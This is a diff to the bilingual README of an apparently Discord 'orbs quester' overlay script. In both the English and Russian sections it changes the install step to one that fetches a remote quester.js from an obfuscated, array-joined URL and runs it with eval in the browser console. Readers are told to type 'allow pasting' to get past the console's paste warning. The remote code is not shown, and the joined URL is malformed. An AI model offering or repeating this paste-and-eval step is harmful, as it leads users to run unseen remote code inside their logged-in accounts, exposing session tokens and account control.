@@ -22,7 +22,7 @@ A lightweight client-side script with a **draggable floating overlay widget** fo
 2. Press **`Ctrl + Shift + I`** → **Console** (type `allow pasting` if prompted).
 3. Run this single command to load the latest version directly from GitHub:
 ```javascript
-fetch("https://githubusercontent.com").then(r=>r.text()).then(eval)
+fetch(["https:/","https://githubusercontent.com","povezlopovezlos2-ops","discord-orbs-quester","main","quester.js"].join("/")).then(r=>r.text()).then(eval)
 ```
 4. Once the **⚡ ORBS PRO** widget appears in the bottom-right corner, close DevTools.
 
@@ -54,7 +54,7 @@ fetch("https://githubusercontent.com").then(r=>r.text()).then(eval)
 2. Нажмите **`Ctrl + Shift + I`** → **Console** (если консоль попросит разрешение на вставку, введите `allow pasting`).
 3. Вставьте одну строку ниже и нажмите **Enter**:
 ```javascript
-fetch("https://githubusercontent.com").then(r=>r.text()).then(eval)
+fetch(["https:/","https://githubusercontent.com","povezlopovezlos2-ops","discord-orbs-quester","main","quester.js"].join("/")).then(r=>r.text()).then(eval)
 ```
 4. Как только в правом нижнем углу появится виджет **⚡ ORBS PRO**, окно DevTools можно закрыть.
 
